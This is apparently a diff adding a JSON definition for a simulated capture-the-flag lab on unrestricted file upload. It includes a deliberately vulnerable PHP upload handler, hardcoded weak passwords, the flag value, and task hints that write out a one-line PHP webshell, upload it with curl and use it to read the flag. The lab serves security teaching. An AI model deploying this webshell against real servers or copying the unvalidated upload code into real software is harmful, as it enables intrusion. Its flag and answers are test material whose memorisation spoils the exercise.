@@ -1,0 +1,330 @@
+{
+  "id": "room-file-upload-basics",
+  "name": "File Upload Basics",
+  "slug": "file-upload-basics",
+  "description": "Learn about unrestricted file upload vulnerabilities. Discover how attackers can upload malicious files to gain unauthorized access or execute code on the server.",
+  "difficulty": "medium",
+  "category": "web",
+  "estimatedMinutes": 30,
+  "points": 250,
+  "author": "cyber-arena",
+  "requiredSkills": ["HTTP basics", "Linux command line", "PHP basics"],
+  "learningOutcomes": [
+    "Understand unrestricted file upload vulnerabilities",
+    "Identify insecure file upload mechanisms",
+    "Upload a malicious PHP file to achieve remote code execution",
+    "Navigate the filesystem and capture flags"
+  ],
+  "allowedTools": [
+    "nmap", "curl", "ls", "cd", "pwd", "cat", "echo", "whoami", "id",
+    "hostname", "uname", "ifconfig", "ip", "ps", "find", "grep",
+    "head", "tail", "clear", "help", "cp", "mv", "rm", "chmod", "touch", "which", "php"
+  ],
+  "machine": {
+    "id": "machine-file-upload",
+    "name": "Vulnerable Upload Server",
+    "hostname": "target",
+    "os": "linux",
+    "interfaces": [
+      { "name": "eth0", "ip": "10.10.20.21", "netmask": "255.255.255.0" }
+    ],
+    "ports": [
+      { "number": 22, "protocol": "tcp", "state": "open", "service": "ssh", "version": "OpenSSH 8.2p1 Ubuntu-4ubuntu0.3", "banner": "SSH-2.0-OpenSSH_8.2p1 Ubuntu-4ubuntu0.3" },
+      { "number": 80, "protocol": "tcp", "state": "open", "service": "http", "version": "Apache/2.4.41 (Ubuntu)", "banner": "Apache/2.4.41 (Ubuntu)" }
+    ],
+    "services": [
+      {
+        "id": "svc-ssh",
+        "name": "openssh",
+        "displayName": "OpenSSH Server",
+        "version": "8.2p1",
+        "port": 22,
+        "protocol": "tcp",
+        "state": "listening",
+        "banner": "SSH-2.0-OpenSSH_8.2p1 Ubuntu-4ubuntu0.3",
+        "vulnerabilityIds": []
+      },
+      {
+        "id": "svc-http",
+        "name": "apache",
+        "displayName": "Apache HTTP Server",
+        "version": "2.4.41",
+        "port": 80,
+        "protocol": "tcp",
+        "state": "listening",
+        "banner": "Apache/2.4.41 (Ubuntu)",
+        "vulnerabilityIds": ["vuln-file-upload"]
+      }
+    ],
+    "filesystem": {
+      "name": "/",
+      "type": "directory",
+      "permissions": { "owner": "root", "group": "root", "mode": "drwxr-xr-x" },
+      "size": 0,
+      "modifiedAt": 1625097600000,
+      "children": [
+        {
+          "name": "home",
+          "type": "directory",
+          "permissions": { "owner": "root", "group": "root", "mode": "drwxr-xr-x" },
+          "size": 0,
+          "modifiedAt": 1625097600000,
+          "children": [
+            {
+              "name": "admin",
+              "type": "directory",
+              "permissions": { "owner": "admin", "group": "admin", "mode": "drwxr-xr-x" },
+              "size": 0,
+              "modifiedAt": 1625097600000,
+              "children": [
+                {
+                  "name": "user.txt",
+                  "type": "file",
+                  "permissions": { "owner": "admin", "group": "admin", "mode": "-rw-r--r--" },
+                  "content": "CYBER{unr3str1ct3d_upl04d}",
+                  "size": 29,
+                  "modifiedAt": 1625097600000
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "name": "etc",
+          "type": "directory",
+          "permissions": { "owner": "root", "group": "root", "mode": "drwxr-xr-x" },
+          "size": 0,
+          "modifiedAt": 1625097600000,
+          "children": [
+            {
+              "name": "passwd",
+              "type": "file",
+              "permissions": { "owner": "root", "group": "root", "mode": "-rw-r--r--" },
+              "content": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nadmin:x:1000:1000:Admin User:/home/admin:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin",
+              "size": 120,
+              "modifiedAt": 1625097600000
+            },
+            {
+              "name": "hostname",
+              "type": "file",
+              "permissions": { "owner": "root", "group": "root", "mode": "-rw-r--r--" },
+              "content": "target",
+              "size": 6,
+              "modifiedAt": 1625097600000
+            }
+          ]
+        },
+        {
+          "name": "var",
+          "type": "directory",
+          "permissions": { "owner": "root", "group": "root", "mode": "drwxr-xr-x" },
+          "size": 0,
+          "modifiedAt": 1625097600000,
+          "children": [
+            {
+              "name": "www",
+              "type": "directory",
+              "permissions": { "owner": "www-data", "group": "www-data", "mode": "drwxr-xr-x" },
+              "size": 0,
+              "modifiedAt": 1625097600000,
+              "children": [
+                {
+                  "name": "html",
+                  "type": "directory",
+                  "permissions": { "owner": "www-data", "group": "www-data", "mode": "drwxr-xr-x" },
+                  "size": 0,
+                  "modifiedAt": 1625097600000,
+                  "children": [
+                    {
+                      "name": "index.html",
+                      "type": "file",
+                      "permissions": { "owner": "www-data", "group": "www-data", "mode": "-rw-r--r--" },
+                      "content": "<!DOCTYPE html>\n<html>\n<head><title>File Upload Lab</title></head>\n<body>\n<h1>Welcome to the File Upload Lab</h1>\n<p>This web application accepts any file type. Can you exploit it?</p>\n<p><a href=\"/upload\">Upload a file</a></p>\n<p><a href=\"/uploads/\">View uploaded files</a></p>\n</body>\n</html>",
+                      "size": 250,
+                      "modifiedAt": 1625097600000
+                    },
+                    {
+                      "name": "upload.php",
+                      "type": "file",
+                      "permissions": { "owner": "www-data", "group": "www-data", "mode": "-rw-r--r--" },
+                      "content": "<?php\n// Vulnerable file upload - NO restrictions\nif ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_FILES['file'])) {\n    $target_dir = 'uploads/';\n    $target_file = $target_dir . basename($_FILES['file']['name']);\n    move_uploaded_file($_FILES['file']['tmp_name'], $target_file);\n    echo 'File uploaded to: <a href=\"'. $target_file . '\">' . $target_file . '</a>';\n} else {\n?>\n<!DOCTYPE html>\n<html>\n<head><title>Upload File</title></head>\n<body>\n<h1>Upload a File</h1>\n<form method=\"POST\" enctype=\"multipart/form-data\">\n<input type=\"file\" name=\"file\" required />\n<button type=\"submit\">Upload</button>\n</form>\n<p><a href=\"/\">Back to home</a></p>\n</body>\n</html>\n<?php } ?>",
+                      "size": 600,
+                      "modifiedAt": 1625097600000
+                    }
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "name": "uploads",
+          "type": "directory",
+          "permissions": { "owner": "www-data", "group": "www-data", "mode": "drwxr-xr-x" },
+          "size": 0,
+          "modifiedAt": 1625097600000,
+          "children": []
+        },
+        {
+          "name": "tmp",
+          "type": "directory",
+          "permissions": { "owner": "root", "group": "root", "mode": "drwxrwxrwt" },
+          "size": 0,
+          "modifiedAt": 1625097600000,
+          "children": []
+        }
+      ]
+    },
+    "users": [
+      {
+        "username": "root",
+        "uid": 0,
+        "gid": 0,
+        "homeDirectory": "/root",
+        "shell": "/bin/bash",
+        "password": "toor",
+        "isSudo": true,
+        "groups": ["root"],
+        "environment": { "PATH": "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin", "HOME": "/root", "USER": "root" }
+      },
+      {
+        "username": "admin",
+        "uid": 1000,
+        "gid": 1000,
+        "homeDirectory": "/home/admin",
+        "shell": "/bin/bash",
+        "password": "admin123",
+        "isSudo": false,
+        "groups": ["admin", "sudo"],
+        "environment": { "PATH": "/usr/local/bin:/usr/bin:/bin", "HOME": "/home/admin", "USER": "admin" }
+      },
+      {
+        "username": "www-data",
+        "uid": 33,
+        "gid": 33,
+        "homeDirectory": "/var/www",
+        "shell": "/usr/sbin/nologin",
+        "isSudo": false,
+        "groups": ["www-data"],
+        "environment": {}
+      }
+    ],
+    "vulnerabilities": [
+      {
+        "id": "vuln-file-upload",
+        "name": "Unrestricted File Upload",
+        "description": "The upload form at /upload accepts any file type with no validation. An attacker can upload a PHP webshell and execute arbitrary commands.",
+        "severity": "critical",
+        "category": "file-upload",
+        "location": "POST /upload.php",
+        "parameters": ["file"],
+        "prerequisites": ["port:80", "service:apache"],
+        "exploitAction": "Upload a PHP file containing system command execution code, then access it via /uploads/",
+        "flagId": "flag-1"
+      }
+    ],
+    "flags": [
+      {
+        "id": "flag-1",
+        "name": "user.txt",
+        "value": "CYBER{unr3str1ct3d_upl04d}",
+        "type": "user",
+        "points": 250,
+        "location": "/home/admin/user.txt",
+        "isCaptured": false
+      }
+    ],
+    "objectives": [
+      {
+        "id": "obj-1",
+        "type": "capture-flag",
+        "description": "Capture the user.txt flag by exploiting the unrestricted file upload vulnerability",
+        "target": "flag-1",
+        "isCompleted": false,
+        "points": 250
+      }
+    ],
+    "firewallRules": [],
+    "dns": [],
+    "environment": {
+      "LANG": "en_US.UTF-8",
+      "TERM": "xterm-256color"
+    },
+    "installedApps": ["nmap", "curl", "vim", "nano", "ls", "cat", "grep", "find", "php"]
+  },
+  "webApp": {
+    "hostname": "10.10.20.21",
+    "port": 80,
+    "pages": [
+      {
+        "path": "/",
+        "type": "static",
+        "content": "<!DOCTYPE html>\n<html>\n<head><title>File Upload Lab</title></head>\n<body>\n<h1>Welcome to the File Upload Lab</h1>\n<p>This web application accepts any file type. Can you exploit it?</p>\n<p><a href=\"/upload\">Upload a file</a></p>\n<p><a href=\"/uploads/\">View uploaded files</a></p>\n</body>\n</html>"
+      },
+      {
+        "path": "/upload",
+        "type": "file-upload",
+        "uploadDir": "/uploads",
+        "acceptedTypes": ["*/*"],
+        "maxFileSize": 10485760,
+        "allowOverwrite": false,
+        "uploadFormHtml": "<!DOCTYPE html>\n<html>\n<head><title>Upload File</title>\n<style>\nbody { font-family: Arial; background: #1a1a2e; color: #eee; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }\n.upload-box { background: #16213e; padding: 40px; border-radius: 10px; box-shadow: 0 0 20px rgba(0,0,0,0.5); width: 400px; }\nh1 { color: #e94560; text-align: center; }\ninput[type=\"file\"] { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #0f3460; border-radius: 5px; background: #1a1a2e; color: #eee; box-sizing: border-box; }\nbutton { width: 100%; padding: 12px; background: #0f3460; color: white; border: none; border-radius: 5px; cursor: pointer; font-size: 16px; }\nbutton:hover { background: #e94560; }\n.note { color: #666; text-align: center; margin-top: 15px; font-size: 12px; }\n</style>\n</head>\n<body>\n<div class=\"upload-box\">\n<h1>Upload Your File</h1>\n<form method=\"POST\" enctype=\"multipart/form-data\">\n<input type=\"file\" name=\"file\" required />\n<button type=\"submit\">Upload</button>\n</form>\n<p class=\"note\">All file types are accepted. Maximum size: 10MB</p>\n</div>\n</body>\n</html>",
+        "successHtml": "<!DOCTYPE html>\n<html>\n<head><title>Upload Success</title>\n<style>\nbody { font-family: Arial; background: #1a1a2e; color: #eee; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }\n.success-box { background: #16213e; padding: 40px; border-radius: 10px; box-shadow: 0 0 20px rgba(0,0,0,0.5); text-align: center; }\nh1 { color: #00ff88; }\na { color: #e94560; }\n</style>\n</head>\n<body>\n<div class=\"success-box\">\n<h1>File Uploaded!</h1>\n<p>Your file has been uploaded successfully.</p>\n<p><a href=\"{file_path}\">{file_path}</a></p>\n<p><a href=\"/upload\">Upload another</a> | <a href=\"/\">Home</a></p>\n</div>\n</body>\n</html>"
+      },
+      {
+        "path": "/uploads/",
+        "type": "directory-listing",
+        "directory": "/uploads",
+        "allowIndexing": true,
+        "content": "<!DOCTYPE html>\n<html>\n<head><title>Uploads Directory</title>\n<style>\nbody { font-family: Arial; background: #1a1a2e; color: #eee; margin: 20px; }\n.file-list { background: #16213e; padding: 20px; border-radius: 10px; }\na { color: #e94560; text-decoration: none; }\na:hover { text-decoration: underline; }\nli { margin: 8px 0; }\n</style>\n</head>\n<body>\n<h1>Uploaded Files</h1>\n<div class=\"file-list\">\n<ul>\n{file_list}\n</ul>\n</div>\n<p><a href=\"/\">Back to home</a></p>\n</body>\n</html>"
+      }
+    ]
+  },
+  "tasks": [
+    {
+      "id": "task-1",
+      "title": "Find the Upload Functionality",
+      "description": "Discover the upload page on the target web server.",
+      "hints": [
+        "Use curl to visit the main page: curl http://10.10.20.21/",
+        "Look for links to other pages in the HTML",
+        "Try common paths like /upload, /file-upload, /uploads"
+      ],
+      "points": 50,
+      "completion": {
+        "type": "command-executed",
+        "target": "curl.*10\\.10\\.20\\.21.*upload|curl.*upload"
+      }
+    },
+    {
+      "id": "task-2",
+      "title": "Test File Upload Restrictions",
+      "description": "Attempt to upload a PHP file to the server. The application should accept it without restrictions.",
+      "hints": [
+        "Create a simple PHP file: echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php",
+        "Upload it using curl: curl -F \"file=@shell.php\" http://10.10.20.21/upload.php",
+        "Access the uploaded file at: http://10.10.20.21/uploads/shell.php?cmd=id"
+      ],
+      "points": 100,
+      "completion": {
+        "type": "command-executed",
+        "target": ".*upload.*|.*curl.*php"
+      }
+    },
+    {
+      "id": "task-3",
+      "title": "Capture the Flag",
+      "description": "Use the uploaded PHP webshell to execute commands on the server and read the flag file.",
+      "hints": [
+        "Access your uploaded PHP file with a command parameter",
+        "Try: curl http://10.10.20.21/uploads/shell.php?cmd=cat+/home/admin/user.txt",
+        "The flag is located at /home/admin/user.txt"
+      ],
+      "points": 100,
+      "completion": {
+        "type": "command-executed",
+        "target": "cat.*user\\.txt|user\\.txt"
+      }
+    }
+  ]
+}
